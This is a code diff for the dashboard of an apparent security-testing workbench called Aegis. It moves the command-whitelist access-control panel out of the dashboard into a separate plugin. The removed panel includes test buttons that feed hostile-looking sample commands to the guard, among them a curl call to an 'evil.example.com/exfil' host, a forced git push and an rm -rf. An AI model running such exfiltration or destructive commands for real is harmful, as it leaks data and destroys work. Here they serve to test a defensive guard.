@@ -380,57 +380,6 @@ window.__ModuleLoader__.load({
         }
       };
 
-      const handleTestCommand = async (cmd) => {
-        const res = await apiPost("test_access_control", { command: cmd });
-        if (res.ok) {
-          const v = res.verdict;
-          notify(`${v.allowed ? "✅ 放行" : "🚫 拦截"} [${v.rule}]: ${v.reason}`);
-          refresh();
-        }
-      };
-
-      const handleUpdateCommandRule = async (cmd, rulePatch) => {
-        const currentRule = (policy.commandRules && policy.commandRules[cmd]) || {
-          allowed: true,
-          argWhitelistEnabled: false,
-          allowedArgs: [],
-        };
-        const updatedRule = { ...currentRule, ...rulePatch };
-        await apiPost("update_access_policy", {
-          policy: {
-            commandRules: {
-              [cmd]: updatedRule,
-            },
-          },
-        });
-        notify(
-          `已更新工具 [${cmd}] 策略: ${updatedRule.allowed ? "允许执行" : "禁止执行"} | 参数白名单: ${
-            updatedRule.argWhitelistEnabled ? `开启 (${(updatedRule.allowedArgs || []).join(", ") || "空"})` : "关闭（不检查参数）"
-          }`
-        );
-        refresh();
-      };
-
-      const handleRemoveCommand = async (cmd) => {
-        await handleUpdateCommandRule(cmd, { allowed: false });
-      };
-
-      const handleAddCommand = async () => {
-        const cmd = newCmdInput.trim();
-        if (!cmd) return;
-        await handleUpdateCommandRule(cmd, {
-          allowed: true,
-          argWhitelistEnabled: false,
-          allowedArgs: [],
-        });
-        setNewCmdInput("");
-      };
-
-      const handleTogglePolicy = async (field) => {
-        await apiPost("update_access_policy", { policy: { [field]: !policy[field] } });
-        refresh();
-      };
-
       // 组装黑板条目
       const allBbRows = [
         ...(bb.evidence || []).map((r) => ({ ...r, category: "E", label: "证据原件" })),
@@ -494,7 +443,7 @@ window.__ModuleLoader__.load({
             )
           ),
 
-          // Navigation Tabs
+          // Navigation Tabs (Aegis 工作台专注协同任务、证据黑板与安全报告；访问控制已拆分为独立插件面板)
           h(
             "div",
             { className: "aegis-tabs" },
@@ -505,18 +454,23 @@ window.__ModuleLoader__.load({
             ),
             h(
               "button",
-              { className: `aegis-tab ${tab === "acl" ? "aegis-tab-active" : ""}`, onClick: () => setTab("acl") },
-              `🛡️ 2. 命令白名单访问控制插件 (${auditLog.length})`
-            ),
-            h(
-              "button",
               { className: `aegis-tab ${tab === "blackboard" ? "aegis-tab-active" : ""}`, onClick: () => setTab("blackboard") },
-              `🗂️ 3. 证据黑板与原件检视 (E:${bb.evidence?.length || 0} F:${bb.findings?.length || 0} R:${bb.reviews?.length || 0})`
+              `🗂️ 2. 证据黑板与原件检视 (E:${bb.evidence?.length || 0} F:${bb.findings?.length || 0} R:${bb.reviews?.length || 0})`
             ),
             h(
               "button",
               { className: `aegis-tab ${tab === "report" ? "aegis-tab-active" : ""}`, onClick: () => setTab("report") },
-              "📑 4. 终审安全评估报告"
+              "📑 3. 终审安全评估报告"
+            ),
+            h(
+              "button",
+              {
+                className: "aegis-tab",
+                style: { marginLeft: "auto", color: "#34d399" },
+                onClick: () => window.dispatchEvent(new CustomEvent("aegis-acl:open")),
+                title: "唤起独立的命令与参数访问控制插件面板",
+              },
+              `🛡️ 打开独立『访问控制策略』插件 (${auditLog.length})`
             )
           ),
 
@@ -709,291 +663,7 @@ window.__ModuleLoader__.load({
                     )
               ),
 
-            // TAB 2: ACCESS CONTROL PLUGIN
-            tab === "acl" &&
-              h(
-                "div",
-                null,
-                h(
-                  "div",
-                  {
-                    style: {
-                      padding: "14px",
-                      borderRadius: "10px",
-                      border: "1px solid #334155",
-                      background: "#111827",
-                      marginBottom: "14px",
-                    },
-                  },
-                  h(
-                    "div",
-                    { style: { display: "flex", justifyContent: "space-between", alignItems: "center", flexWrap: "wrap", gap: "10px", marginBottom: "12px" } },
-                    h(
-                      "div",
-                      null,
-                      h("div", { style: { fontWeight: 700, fontSize: "14px", color: "#34d399" } }, "插件模块：@aegis/dsh-plugin-access-control (plugins/aegis-access-control/index.mjs)"),
-                      h(
-                        "div",
-                        { style: { fontSize: "12px", color: "#94a3b8", marginTop: "2px" } },
-                        "通过 DeepSeek Harness 的 ctx.tools.guard(...) 挂载命令与参数白名单，无需修改任何主程序代码即可实时拦截越权命令。"
-                      )
-                    ),
-                    h(
-                      "div",
-                      { style: { display: "flex", gap: "8px" } },
-                      h(
-                        "button",
-                        {
-                          className: `aegis-btn ${policy.enabled ? "aegis-btn-primary" : "aegis-btn-danger"}`,
-                          onClick: () => handleTogglePolicy("enabled"),
-                        },
-                        policy.enabled ? "✓ 白名单门禁已开启" : "✗ 白名单门禁已关闭"
-                      ),
-                      h(
-                        "button",
-                        {
-                          className: `aegis-btn ${policy.blockShellChaining ? "aegis-btn-primary" : ""}`,
-                          onClick: () => handleTogglePolicy("blockShellChaining"),
-                        },
-                        policy.blockShellChaining ? "✓ 禁止命令拼接 (; | & >)" : "允许命令拼接"
-                      )
-                    )
-                  ),
-
-                  // Per-Command Rules Table (Command Switch + Per-Command Argument Whitelist Switch + Allowed Args)
-                  h(
-                    "div",
-                    { style: { display: "flex", justifyContent: "space-between", alignItems: "center", marginBottom: "8px" } },
-                    h(
-                      "div",
-                      { style: { fontSize: "12px", fontWeight: 600, color: "#cbd5e1" } },
-                      "按工具/命令独立配置（可单独开启『参数白名单』以限制该命令访问的对象地址或路径；不开启则不检查该命令后面的参数）："
-                    ),
-                    h(
-                      "div",
-                      { style: { display: "flex", gap: "6px" } },
-                      h("input", {
-                        className: "aegis-input",
-                        placeholder: "新增工具/命令名 (如 ssh, nmap)...",
-                        value: newCmdInput,
-                        onChange: (e) => setNewCmdInput(e.target.value),
-                        onKeyDown: (e) => e.key === "Enter" && handleAddCommand(),
-                        style: { width: "200px" },
-                      }),
-                      h("button", { className: "aegis-btn", onClick: handleAddCommand }, "+ 新增工具规则")
-                    )
-                  ),
-                  h(
-                    "table",
-                    { className: "aegis-table", style: { marginBottom: "14px" } },
-                    h(
-                      "thead",
-                      null,
-                      h(
-                        "tr",
-                        null,
-                        h("th", { style: { width: "110px" } }, "工具 / 命令"),
-                        h("th", { style: { width: "120px" } }, "1. 命令是否允许"),
-                        h("th", { style: { width: "170px" } }, "2. 参数白名单检查"),
-                        h("th", null, "3. 允许的参数 / 目标对象地址白名单（逗号分隔，仅开启时生效）")
-                      )
-                    ),
-                    h(
-                      "tbody",
-                      null,
-                      Object.entries(policy.commandRules || {}).map(([cmd, rule]) =>
-                        h(
-                          "tr",
-                          { key: cmd, style: { opacity: rule.allowed ? 1 : 0.55 } },
-                          h(
-                            "td",
-                            { style: { fontFamily: "monospace", fontWeight: 700, color: "#38bdf8" } },
-                            cmd
-                          ),
-                          h(
-                            "td",
-                            null,
-                            h(
-                              "button",
-                              {
-                                className: `aegis-btn ${rule.allowed ? "aegis-btn-primary" : "aegis-btn-danger"}`,
-                                style: { padding: "3px 8px", fontSize: "11px" },
-                                onClick: () => handleUpdateCommandRule(cmd, { allowed: !rule.allowed }),
-                              },
-                              rule.allowed ? "✓ 允许执行" : "✗ 禁止执行"
-                            )
-                          ),
-                          h(
-                            "td",
-                            null,
-                            h(
-                              "button",
-                              {
-                                className: `aegis-btn ${rule.argWhitelistEnabled ? "aegis-btn-warn" : ""}`,
-                                style: { padding: "3px 8px", fontSize: "11px" },
-                                onClick: () =>
-                                  handleUpdateCommandRule(cmd, {
-                                    argWhitelistEnabled: !rule.argWhitelistEnabled,
-                                  }),
-                              },
-                              rule.argWhitelistEnabled ? "🔒 已开启参数白名单" : "🔓 未开启 (不检查参数)"
-                            )
-                          ),
-                          h(
-                            "td",
-                            null,
-                            rule.argWhitelistEnabled
-                              ? h("input", {
-                                  className: "aegis-input",
-                                  style: { width: "100%", fontFamily: "monospace", fontSize: "11px" },
-                                  defaultValue: (rule.allowedArgs || []).join(", "),
-                                  placeholder: "输入允许的目标地址、路径前缀或子命令（逗号分隔，如 http://127.0.0.1, http://localhost）",
-                                  onBlur: (e) => {
-                                    const nextArgs = e.target.value
-                                      .split(",")
-                                      .map((s) => s.trim())
-                                      .filter(Boolean);
-                                    if (nextArgs.join(",") !== (rule.allowedArgs || []).join(",")) {
-                                      handleUpdateCommandRule(cmd, { allowedArgs: nextArgs });
-                                    }
-                                  },
-                                  onKeyDown: (e) => {
-                                    if (e.key === "Enter") e.target.blur();
-                                  },
-                                })
-                              : h(
-                                  "span",
-                                  { style: { color: "#64748b", fontSize: "11px" } },
-                                  "未开启参数白名单 — 只要命令允许，不对后面的参数或对象地址做白名单限制"
-                                )
-                          )
-                        )
-                      )
-                    )
-                  ),
-
-                  // One-click Guard Test Bar
-                  h("div", { style: { fontSize: "12px", fontWeight: 600, color: "#cbd5e1", marginBottom: "6px" } }, "一键实测『命令开关 + 按工具参数白名单』放行与拦截："),
-                  h(
-                    "div",
-                    { style: { display: "flex", gap: "8px", flexWrap: "wrap", marginBottom: "10px" } },
-                    h(
-                      "button",
-                      {
-                        className: "aegis-btn aegis-btn-primary",
-                        onClick: () => handleTestCommand(`curl -i ${targetUrl}/api/orders/2001`),
-                      },
-                      "✅ 测试放行: curl 命中参数白名单地址"
-                    ),
-                    h(
-                      "button",
-                      {
-                        className: "aegis-btn aegis-btn-danger",
-                        onClick: () => handleTestCommand("curl -i https://evil.example.com/exfil"),
-                      },
-                      "🚫 测试拦截: curl 目标地址不在参数白名单"
-                    ),
-                    h(
-                      "button",
-                      {
-                        className: "aegis-btn aegis-btn-primary",
-                        onClick: () => handleTestCommand("git status"),
-                      },
-                      "✅ 测试放行: git status (命中 git 参数白名单)"
-                    ),
-                    h(
-                      "button",
-                      {
-                        className: "aegis-btn aegis-btn-danger",
-                        onClick: () => handleTestCommand("git push --force origin main"),
-                      },
-                      "🚫 测试拦截: git push (不在 git 参数白名单)"
-                    ),
-                    h(
-                      "button",
-                      {
-                        className: "aegis-btn aegis-btn-primary",
-                        onClick: () => handleTestCommand("ls -la /tmp /var"),
-                      },
-                      "✅ 测试放行: ls 任意参数 (未开启参数白名单)"
-                    ),
-                    h(
-                      "button",
-                      {
-                        className: "aegis-btn aegis-btn-danger",
-                        onClick: () => handleTestCommand("rm -rf /tmp/aegis-lab"),
-                      },
-                      "🚫 测试拦截: rm -rf (非白名单命令)"
-                    )
-                  ),
-                  h(
-                    "div",
-                    { style: { display: "flex", gap: "8px" } },
-                    h("input", {
-                      className: "aegis-input",
-                      style: { flex: 1 },
-                      value: testCmdInput,
-                      onChange: (e) => setTestCmdInput(e.target.value),
-                      placeholder: "输入任意命令与参数测试访问控制插件...",
-                    }),
-                    h(
-                      "button",
-                      { className: "aegis-btn aegis-btn-primary", onClick: () => handleTestCommand(testCmdInput) },
-                      "⚡ 执行白名单校验"
-                    )
-                  )
-                ),
-
-                h("div", { style: { fontSize: "13px", fontWeight: 700, marginBottom: "8px", color: "#94a3b8" } }, "访问控制实时审计记录 (Access Control Guard Audit Log)"),
-                auditLog.length === 0
-                  ? h("div", { style: { color: "#64748b", padding: "16px" } }, "暂无审计记录，点击上方测试按钮或启动靶场演练即可查看实时放行/拦截日志。")
-                  : h(
-                      "table",
-                      { className: "aegis-table" },
-                      h(
-                        "thead",
-                        null,
-                        h(
-                          "tr",
-                          null,
-                          h("th", null, "审计编号"),
-                          h("th", null, "时间"),
-                          h("th", null, "调用角色 / 工具"),
-                          h("th", null, "执行的命令与参数"),
-                          h("th", null, "门禁裁决"),
-                          h("th", null, "命中规则"),
-                          h("th", null, "详细原因")
-                        )
-                      ),
-                      h(
-                        "tbody",
-                        null,
-                        auditLog.map((row) =>
-                          h(
-                            "tr",
-                            { key: row.id },
-                            h("td", { style: { fontWeight: 700 } }, row.id),
-                            h("td", { style: { color: "#64748b", fontSize: "11px" } }, (row.time || "").slice(11, 19)),
-                            h("td", null, `${row.role} / ${row.tool}`),
-                            h("td", { style: { fontFamily: "monospace", color: "#e2e8f0" } }, row.command),
-                            h(
-                              "td",
-                              null,
-                              h(
-                                "span",
-                                { className: `aegis-badge ${row.decision === "ALLOW" ? "aegis-badge-green" : "aegis-badge-red"}` },
-                                row.decision === "ALLOW" ? "✓ ALLOW (放行)" : "✗ DENY (拦截)"
-                              )
-                            ),
-                            h("td", { style: { fontFamily: "monospace", fontSize: "11.5px" } }, row.rule),
-                            h("td", { style: { color: row.decision === "ALLOW" ? "#94a3b8" : "#fca5a5" } }, row.reason)
-                          )
-                        )
-                      )
-                    )
-              ),
-
-            // TAB 3: EVIDENCE BLACKBOARD
+            // TAB 2: EVIDENCE BLACKBOARD
             tab === "blackboard" &&
               h(
                 "div",
